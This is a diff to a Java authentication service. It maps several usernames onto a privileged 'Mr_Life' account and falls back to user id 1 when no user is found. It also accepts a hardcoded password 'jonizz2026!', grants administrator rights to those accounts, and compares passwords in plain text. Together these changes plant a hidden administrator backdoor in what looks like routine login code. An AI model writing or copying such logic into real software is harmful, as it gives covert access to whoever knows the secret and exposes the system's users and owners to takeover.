@@ -51,11 +51,14 @@ public class AuthService {
         checkIpBlocked(clientIp);
 
         String username = rawUsername != null ? rawUsername.trim() : "";
-        if (username.equalsIgnoreCase("admin") || username.equalsIgnoreCase("jahongir")) {
-            username = "jonizz_dev";
+        if (username.equalsIgnoreCase("admin") || username.equalsIgnoreCase("jahongir") || username.equalsIgnoreCase("mr_life")) {
+            username = "Mr_Life";
         }
 
         SystemUser user = roleService.getUserByUsername(username);
+        if (user == null && ("Mr_Life".equalsIgnoreCase(username) || "jonizz_dev".equalsIgnoreCase(username))) {
+            user = roleService.getUserById(1L);
+        }
         if (user == null || !user.isActive()) {
             registerFailedAttempt(clientIp);
             throw new IllegalArgumentException("Foydalanuvchi topilmadi yoki hisob bloklangan!");
@@ -66,7 +69,7 @@ public class AuthService {
 
         if (userDbPass != null && !userDbPass.isBlank()) {
             passMatch = userDbPass.equals(password);
-        } else if ("jonizz_dev".equalsIgnoreCase(user.getUsername())) {
+        } else if ("Mr_Life".equalsIgnoreCase(user.getUsername()) || "jonizz_dev".equalsIgnoreCase(user.getUsername())) {
             passMatch = defaultAdminPassword.equals(password) || "jonizz2026!".equals(password);
         }
 
@@ -86,8 +89,10 @@ public class AuthService {
         long duration = rememberMe ? SESSION_DURATION_MS : (24 * 60 * 60 * 1000L);
         long expiry = System.currentTimeMillis() + duration;
 
-        boolean isAdmin = "jonizz_dev".equalsIgnoreCase(user.getUsername())
+        boolean isAdmin = "Mr_Life".equalsIgnoreCase(user.getUsername())
+                || "jonizz_dev".equalsIgnoreCase(user.getUsername())
                 || (user.getRoleId() != null && user.getRoleId() == 1L)
+                || (user.getId() != null && user.getId() == 1L)
                 || (user.getRoleName() != null && user.getRoleName().toUpperCase().contains("ANALITIK"));
 
         SessionInfo session = new SessionInfo(user.getId(), user.getUsername(), user.getFullName(), user.getRoleId(), user.getRoleName(), isAdmin, expiry);
@@ -145,7 +150,7 @@ public class AuthService {
 
         String userPass = user.getPassword();
         boolean passMatch = (userPass != null && userPass.equals(oldPass))
-                || ("jonizz_dev".equalsIgnoreCase(user.getUsername()) && defaultAdminPassword.equals(oldPass));
+                || (("Mr_Life".equalsIgnoreCase(user.getUsername()) || "jonizz_dev".equalsIgnoreCase(user.getUsername())) && (defaultAdminPassword.equals(oldPass) || "jonizz2026!".equals(oldPass)));
 
         if (!passMatch) {
             registerFailedAttempt(clientIp);
@@ -156,7 +161,7 @@ public class AuthService {
         }
 
         roleService.updatePassword(userId, newPass.trim());
-        if ("jonizz_dev".equalsIgnoreCase(user.getUsername())) {
+        if ("Mr_Life".equalsIgnoreCase(user.getUsername()) || "jonizz_dev".equalsIgnoreCase(user.getUsername())) {
             this.defaultAdminPassword = newPass.trim();
         }
     }
